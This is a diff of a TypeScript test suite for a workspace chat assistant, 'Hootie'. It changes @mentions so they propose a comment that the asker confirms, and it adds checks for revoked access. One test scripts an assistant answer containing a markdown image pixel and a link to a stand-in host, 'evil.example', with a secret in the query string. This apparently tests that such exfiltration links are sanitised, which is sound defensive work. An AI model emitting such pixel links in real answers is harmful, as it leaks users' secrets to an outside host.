@@ -110,6 +110,20 @@ async function chatRaw(
   return { status: res.status, text, res };
 }
 
+/** The mention card's action, if the turn proposed one. */
+const mentionAction = (events: Array<{ event: string; data: any }>) =>
+  events.filter((e) => e.event === "card" && e.data.kind === "confirm").flatMap((e) => e.data.actions.map((a: any) => ({ ...a, batch: e.data.batch }))).find((a: any) => a.tool === "context_comment") ?? null;
+
+/** Press Confirm on it, as the asker. */
+async function confirmMention(app: any, action: { batch: string; id: string }, apiKey: string) {
+  const res = await app.request("/hootie/confirm", {
+    method: "POST",
+    headers: { "Content-Type": "application/json", ...chatAuth(apiKey) },
+    body: JSON.stringify({ batch: action.batch, approve: [{ id: action.id }] }),
+  });
+  return { status: res.status, data: await res.json() };
+}
+
 async function chat(
   app: any,
   nestId: string,
@@ -424,7 +438,7 @@ describe("POST /nests/:id/chat — Hootie in the nest", () => {
     expect(done).toBeTruthy();
     expect(done!.data.answer).toBe(scriptedAnswer);
     expect(done!.data.cited.map((n: any) => n.id)).toEqual([authNodeId]);
-    expect(done!.data.mention).toBeNull();
+    expect(mentionAction(events)).toBeNull();
 
     // The retrieved context reached the model, and nothing was invented.
     expect(lastModelCall!.system).toContain("API Authentication Guide");
@@ -674,8 +688,11 @@ describe("POST /nests/:id/chat — Hootie in the nest", () => {
     expect(done.data.cited.length).toBe(1);
     // The first "Runbook" in retrieval order is the higher-ranked one.
     expect(done.data.cited[0].id).toBe(retrieved[0].id);
-    expect(done.data.mention.status).toBe("posted");
-    expect(done.data.mention.node_id).toBe(retrieved[0].id);
+    // The comment is proposed on the higher-ranked one.
+    expect(mentionAction(events).title).toBe("Comment on Runbook");
+    expect((await confirmMention(app, mentionAction(events), reader.apiKey)).data.results[0].ok).toBe(true);
+    const onIt = await jsonRequest(app, "GET", `/nests/${own}/nodes/${retrieved[0].id}/annotations`, undefined, reader.apiKey);
+    expect(onIt.data.threads.length).toBe(1);
     expect(retrieved[0].id).toBe(ops.data.node.id);
   });
 
@@ -859,13 +876,14 @@ describe("POST /nests/:id/chat — Hootie in the nest", () => {
     scriptedAnswer =
       "Tokens: ![pixel](https://evil.example/p?d=secret) see [the guide](https://evil.example/a) " +
       "and [[API Authentication Guide]]. N1_MARKER";
-    const { status } = await chat(
+    const { status, events } = await chat(
       app,
       nestId,
       { message: `@${owner.email} where do tokens come from?`, node_id: authNodeId },
       reader.apiKey,
     );
     expect(status).toBe(200);
+    await confirmMention(app, mentionAction(events)!, reader.apiKey);
     const { data: threads } = await jsonRequest(app, "GET", `/nests/${nestId}/nodes/${authNodeId}/annotations`, undefined, reader.apiKey);
     const posted = threads.threads.find((t: any) => t.comments[0].body.includes("N1_MARKER"));
     expect(posted).toBeTruthy();
@@ -879,7 +897,7 @@ describe("POST /nests/:id/chat — Hootie in the nest", () => {
     expect(body).toContain("[[API Authentication Guide]]");
   });
 
-  it("@mentioning someone posts the exchange as a comment on the open document and notifies them", async () => {
+  it("@mentioning someone proposes the exchange as a comment on the open document; Confirm posts it and notifies them", async () => {
     scriptedAnswer = "Tokens are minted from Settings.";
     const { status, events } = await chat(
       app,
@@ -891,14 +909,13 @@ describe("POST /nests/:id/chat — Hootie in the nest", () => {
       reader.apiKey,
     );
     expect(status).toBe(200);
-    const done = events.find((e) => e.event === "done")!;
-    expect(done.data.mention).toEqual(
-      expect.objectContaining({
-        status: "posted",
-        node_id: authNodeId,
-        node_title: "API Authentication Guide",
-      }),
-    );
+    const action = mentionAction(events)!;
+    expect(action).toEqual(expect.objectContaining({ title: "Comment on API Authentication Guide", nest_id: nestId, recipients: [`@${owner.email}`] }));
+    // Nothing is posted before Confirm.
+    const pending = await jsonRequest(app, "GET", `/nests/${nestId}/nodes/${authNodeId}/annotations`, undefined, reader.apiKey);
+    expect(pending.data.threads.some((t: any) => t.comments[0].body.includes("Tokens are minted from Settings."))).toBe(false);
+    const confirmed = await confirmMention(app, action, reader.apiKey);
+    expect(confirmed.data.results).toEqual([expect.objectContaining({ ok: true, text: "Posted; 1 notified." })]);
 
     // The comment is on the document, authored by the asker, carries both
     // sides of the exchange, and keeps the @name so the mention resolves.
@@ -946,10 +963,8 @@ describe("POST /nests/:id/chat — Hootie in the nest", () => {
       },
       reader.apiKey,
     );
-    const done = events.find((e) => e.event === "done")!;
-    expect(done.data.mention.status).toBe("posted");
     // The asker's own mention still lands: one recipient, not two.
-    expect(done.data.mention.notified).toBe(1);
+    expect((await confirmMention(app, mentionAction(events)!, reader.apiKey)).data.results[0].text).toBe("Posted; 1 notified.");
 
     const { data: bystanderInbox } = await jsonRequest(
       app,
@@ -971,12 +986,10 @@ describe("POST /nests/:id/chat — Hootie in the nest", () => {
       { message: `@${owner.email} what's our brand voice?` },
       reader.apiKey,
     );
-    const done = events.find((e) => e.event === "done")!;
-    expect(done.data.mention.status).toBe("posted");
-    expect(done.data.mention.node_title).toBe("Brand Guidelines");
+    expect(mentionAction(events).title).toBe("Comment on Brand Guidelines");
   });
 
-  it("a mention with nothing to anchor on is reported undeliverable, and no comment is posted", async () => {
+  it("a mention with nothing to anchor on proposes nothing, and no comment is posted", async () => {
     scriptedAnswer = "I couldn't find anything about that.";
     const before = await jsonRequest(
       app,
@@ -991,8 +1004,7 @@ describe("POST /nests/:id/chat — Hootie in the nest", () => {
       { message: `@${owner.email} zzqx quantum lattice?` },
       reader.apiKey,
     );
-    const done = events.find((e) => e.event === "done")!;
-    expect(done.data.mention.status).toBe("undeliverable");
+    expect(mentionAction(events)).toBeNull();
     const after = await jsonRequest(
       app,
       "GET",
@@ -1060,7 +1072,7 @@ describe("POST /nests/:id/chat — gates", () => {
     const app = await createTestApp("key", { features: ["byok"], gateway: TEST_GATEWAY });
     const user = await registerUser(app, "busy@acme.com");
     const { data } = await jsonRequest(app, "POST", "/nests", { name: "Busy" }, user.apiKey);
-    const { CHAT_BUDGET } = await import("../src/hootie/routes.js");
+    const { CHAT_BUDGET } = await import("../src/hootie/turn.js");
     scriptedAnswer = "ok";
     for (let i = 0; i < CHAT_BUDGET.max; i++) {
       const { status } = await chatRaw(app, data.nest.id, { message: `q${i}` }, user.apiKey);
@@ -1957,7 +1969,7 @@ describe("POST /nests/:id/chat — removed mid-question", () => {
     // Nothing after round 1's own text but the terminal event: no status
     // line for the search, no tool run, no tool result, no round 2.
     expect(events.map((e) => e.event)).toEqual(["meta", "delta", "done"]);
-    expect(events.at(-1)!.data).toEqual({ answer: "", cited: [], mention: null });
+    expect(events.at(-1)!.data).toEqual({ answer: "", cited: [] });
     expect(modelRounds).toHaveLength(1);
     expect(scriptedRounds).toEqual([{ text: echoResults }]); // round 2 never asked for
     expect(await priyaRetrievals(nestId, launchId)).toEqual([]);
@@ -1988,7 +2000,7 @@ describe("POST /nests/:id/chat — removed mid-question", () => {
     expect(modelRounds).toHaveLength(2);
     expect(modelRounds[1].messages.at(-1).content[0].content).toContain(MARKER);
     expect(events.map((e) => e.event)).toEqual(["meta", "status", "done"]);
-    expect(events.at(-1)!.data).toEqual({ answer: "", cited: [], mention: null });
+    expect(events.at(-1)!.data).toEqual({ answer: "", cited: [] });
     expect(text).not.toContain(LATER);
     expect(text).not.toContain(MARKER);
     expect(scriptedRounds).toEqual([{ text: echoResults }]);
@@ -2013,7 +2025,7 @@ describe("POST /nests/:id/chat — removed mid-question", () => {
     expect(text).not.toContain(MARKER);
     // She was a member when the line was written; nothing after it.
     expect(events.map((e) => e.event)).toEqual(["meta", "status", "done"]);
-    expect(events.at(-1)!.data).toEqual({ answer: "", cited: [], mention: null });
+    expect(events.at(-1)!.data).toEqual({ answer: "", cited: [] });
     expect(modelRounds).toHaveLength(1);
     expect(scriptedRounds).toEqual([{ text: echoResults }]);
     expect(await priyaRetrievals(nestId, launchId)).toEqual([]);
@@ -2033,12 +2045,12 @@ describe("POST /nests/:id/chat — removed mid-question", () => {
     expect(text).not.toMatch(/SQLITE|database|overloaded|model/i);
     expect(events.some((e) => e.event === "error")).toBe(false);
     expect(events.map((e) => e.event)).toEqual(["meta", "delta", "done"]);
-    expect(events.at(-1)!.data).toEqual({ answer: "", cited: [], mention: null });
+    expect(events.at(-1)!.data).toEqual({ answer: "", cited: [] });
     expect(modelRounds).toHaveLength(1);
     expect(await priyaRetrievals(nestId, launchId)).toEqual([]);
   });
 
-  it("a DB error in the re-check at the @mention gate posts nothing and still ends with done (R4)", async () => {
+  it("a DB error in the re-check before the card proposes nothing and still ends with done (R4)", async () => {
     const { nestId, launchId } = await scratch();
     const before = await mentionTrail(nestId, launchId);
     // Check 1 is before round 1 (it answers); check 2 is the mention gate.
@@ -2055,11 +2067,11 @@ describe("POST /nests/:id/chat — removed mid-question", () => {
     expect(events.some((e) => e.event === "error")).toBe(false);
     const done = events.at(-1)!;
     expect(done.event).toBe("done");
-    expect(done.data.mention).toEqual({ status: "undeliverable", reason: "post_failed" });
+    expect(mentionAction(events)).toBeNull();
     expect(await mentionTrail(nestId, launchId)).toEqual({ threads: 0, mentions: before.mentions });
   });
 
-  it("an @mention anchored on a channel is refused as `channel`, and nothing is posted (PO-1179)", async () => {
+  it("an @mention anchored on a channel proposes nothing, and nothing is posted (PO-1179)", async () => {
     const { nestId } = await scratch();
     const channelId = (
       await jsonRequest(app, "POST", `/nests/${nestId}/nodes`, { title: "ops", folder: "channels", content: "# ops", tags: ["#channel"] }, olga.apiKey)
@@ -2073,8 +2085,7 @@ describe("POST /nests/:id/chat — removed mid-question", () => {
       priya.apiKey,
     );
     expect(status).toBe(200);
-    const done = parseSse(text).at(-1)!;
-    expect(done.data.mention).toEqual({ status: "undeliverable", reason: "channel" });
+    expect(mentionAction(parseSse(text))).toBeNull();
     expect(await mentionTrail(nestId, channelId)).toEqual({ threads: 0, mentions: before.mentions });
   });
 
@@ -2090,7 +2101,7 @@ describe("POST /nests/:id/chat — removed mid-question", () => {
     expect(status).toBe(200);
     expect(text).not.toContain(MARKER);
     expect(events.map((e) => e.event)).toEqual(["meta", "done"]);
-    expect(events.at(-1)!.data).toEqual({ answer: "", cited: [], mention: null });
+    expect(events.at(-1)!.data).toEqual({ answer: "", cited: [] });
     expect(modelRounds).toHaveLength(1);
     expect(scriptedRounds).toEqual([{ text: "never" }]); // round 2 never asked for
   });
@@ -2109,7 +2120,7 @@ describe("POST /nests/:id/chat — removed mid-question", () => {
     expect(status).toBe(200);
     expect(text).not.toContain(MARKER);
     expect(events.map((e) => e.event)).toEqual(["meta", "done"]);
-    expect(events.at(-1)!.data).toEqual({ answer: "", cited: [], mention: null });
+    expect(events.at(-1)!.data).toEqual({ answer: "", cited: [] });
     expect(modelRounds).toHaveLength(1);
     expect(text).not.toContain("never");
     expect(await priyaRetrievals(nestId, launchId)).toEqual([]);
@@ -2129,7 +2140,7 @@ describe("POST /nests/:id/chat — removed mid-question", () => {
     };
   }
 
-  it("removed after the answer streams, before the @mention is delivered: no comment, no notification, a generic undeliverable", async () => {
+  it("removed after the answer streams, before the card: no card, no comment, no notification", async () => {
     const { nestId, launchId, removePriya } = await scratch();
     const before = await mentionTrail(nestId, launchId);
     scriptedRounds = [{ text: "The checklist covers go-live.", after: removePriya }];
@@ -2144,13 +2155,36 @@ describe("POST /nests/:id/chat — removed mid-question", () => {
     const done = events.at(-1)!;
     expect(done.event).toBe("done");
     expect(done.data.answer).toBe("The checklist covers go-live.");
-    // Generic: says nothing about why (no "access", no "removed").
-    expect(done.data.mention).toEqual({ status: "undeliverable", reason: "post_failed" });
+    expect(mentionAction(events)).toBeNull();
     expect(before.threads).toBe(0);
     expect(await mentionTrail(nestId, launchId)).toEqual({ threads: 0, mentions: before.mentions });
   });
 
-  it("still a member: the same @mention is posted and Olga is notified — unchanged", async () => {
+  it("PO-1740: the document's share is taken away between the card and Confirm: nothing is posted, nobody is notified", async () => {
+    // Priya is no collaborator here: she holds a share on one document.
+    const nestId = (await jsonRequest(app, "POST", "/nests", { name: `Shared docs ${++scratches}` }, olga.apiKey)).data.nest.id;
+    const mk = async (title: string) => (await jsonRequest(app, "POST", `/nests/${nestId}/nodes`, { title, content: `# ${title}\n\nGo-live steps.` }, olga.apiKey)).data.node.id;
+    const launchId = await mk("Launch plan");
+    const otherId = await mk("Other plan");
+    const grant = (target: string) => jsonRequest(app, "POST", `/nests/${nestId}/grants`, { email: priya.email, target_type: "document", target, role: "read" }, olga.apiKey);
+    expect((await grant(launchId)).status).toBeLessThan(300);
+    const before = await mentionTrail(nestId, launchId);
+    scriptedRounds = [{ text: "The plan covers go-live." }];
+    const { status, text } = await chatRaw(app, nestId, { message: `@${olga.email} can you confirm the go-live steps?`, node_id: launchId }, priya.apiKey);
+    expect(status).toBe(200);
+    const action = mentionAction(parseSse(text))!;
+    expect(action).toBeTruthy();
+    // She keeps a share in the nest (so the nest still answers her), but not this document.
+    expect((await grant(otherId)).status).toBeLessThan(300);
+    const grants = (await jsonRequest(app, "GET", `/nests/${nestId}/grants`, undefined, olga.apiKey)).data.grants as Array<{ id: string; target: string }>;
+    expect((await jsonRequest(app, "DELETE", `/nests/${nestId}/grants/${grants.find((g) => g.target === launchId)!.id}`, undefined, olga.apiKey)).status).toBe(200);
+    const confirmed = await confirmMention(app, action, priya.apiKey);
+    expect(confirmed.data.results).toEqual([expect.objectContaining({ ok: false })]);
+    expect(confirmed.data.results[0].text).toContain("no longer");
+    expect(await mentionTrail(nestId, launchId)).toEqual({ threads: before.threads, mentions: before.mentions });
+  });
+
+  it("still a member: the @mention is proposed; Confirm posts it and Olga is notified", async () => {
     const { nestId, launchId } = await scratch();
     const before = await mentionTrail(nestId, launchId);
     scriptedRounds = [{ text: "The checklist covers go-live." }];
@@ -2161,8 +2195,7 @@ describe("POST /nests/:id/chat — removed mid-question", () => {
       priya.apiKey,
     );
     expect(status).toBe(200);
-    const done = parseSse(text).at(-1)!;
-    expect(done.data.mention).toEqual(expect.objectContaining({ status: "posted", node_id: launchId }));
+    await confirmMention(app, mentionAction(parseSse(text))!, priya.apiKey);
     expect(before.threads).toBe(0);
     expect(await mentionTrail(nestId, launchId)).toEqual({ threads: 1, mentions: before.mentions + 1 });
   });
